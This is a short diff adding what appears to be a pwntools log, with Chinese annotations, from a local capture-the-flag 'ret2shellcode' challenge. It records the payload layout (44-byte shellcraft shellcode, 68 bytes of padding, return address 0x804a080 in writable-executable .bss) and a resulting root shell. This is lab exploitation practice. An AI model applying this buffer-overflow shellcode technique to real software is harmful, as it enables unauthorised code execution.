@@ -1,0 +1,11 @@
+[*] buf2 (.bss, 可写可执行) = 0x804a080
+[*] shellcraft sh() = 44 字节，会被 strncpy 原样搬进 buf2
+[*] payload = shellcode + 68 字节填充 + p32(0x804a080)
+[x] Starting local process '/work/challenges/ret2shellcode/ret2shellcode'
+[+] Starting local process '/work/challenges/ret2shellcode/ret2shellcode': pid 15
+
+bye bye ~PWNED
+uid=0(root) gid=0(root) groups=0(root)
+EXIT_OK
+[*] Stopped process '/work/challenges/ret2shellcode/ret2shellcode' (pid 15)
+[✓] shell 取证成功
